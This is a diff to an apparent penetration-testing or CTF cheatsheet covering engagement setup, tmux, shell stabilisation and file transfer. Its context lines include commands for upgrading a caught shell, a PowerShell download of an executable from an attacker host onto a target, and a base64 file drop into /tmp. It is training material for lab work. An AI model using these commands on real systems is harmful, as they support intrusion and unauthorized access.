@@ -15,7 +15,6 @@
 | Data handling | What can actually be exfiltrated for PoC |
 | Reporting deadline | Confirm format up front |
 
-For HTB/THM/picoCTF labs the ROE is the platform's ToS — the main things that matter are not sharing active-machine/challenge solutions publicly, and not touching out-of-scope hosts on a shared VPN.
 
 ## Environment Variables — Set Once Per Engagement
 
@@ -32,15 +31,6 @@ mkdir -p recon exploit loot
 echo "$TARGET $DOMAIN" | sudo tee -a /etc/hosts
 ```
 
-## Environment Checklist
-
-- [ ] VPN connected to the target range
-- [ ] Obsidian engagement note created from the template in [10 · Reporting](10-reporting.md)
-- [ ] tmux session up: recon / shell / notes / proxychains panes
-- [ ] Env vars exported, `recon/exploit/loot` dirs created
-- [ ] Burp running, browser proxied
-- [ ] Screenshot tool ready (Flameshot)
-
 ## tmux Quick Reference
 
 | Keybind | Action |
@@ -52,13 +42,14 @@ echo "$TARGET $DOMAIN" | sudo tee -a /etc/hosts
 | `Ctrl+B [` | Scroll mode (`q` to exit) |
 | `Ctrl+B d` | Detach session |
 
-## Shell Stabilisation — Always Do This
+## Shell Stabilisation
 
 ```bash
 # Method 1 — Python PTY
 python3 -c 'import pty; pty.spawn("/bin/bash")'
 # Ctrl+Z
 stty raw -echo; fg
+stty size
 export TERM=xterm; stty rows 50 cols 220
 
 # Method 2 — script (when python3 isn't present)
@@ -89,5 +80,3 @@ iwr -uri http://$HOST:8080/file.exe -OutFile C:\Windows\Temp\file.exe
 base64 -w0 file.sh                                   # attacker
 echo "<base64string>" | base64 -d > /tmp/file.sh      # target
 ```
-
-*[← Back to Index](./README.md)*
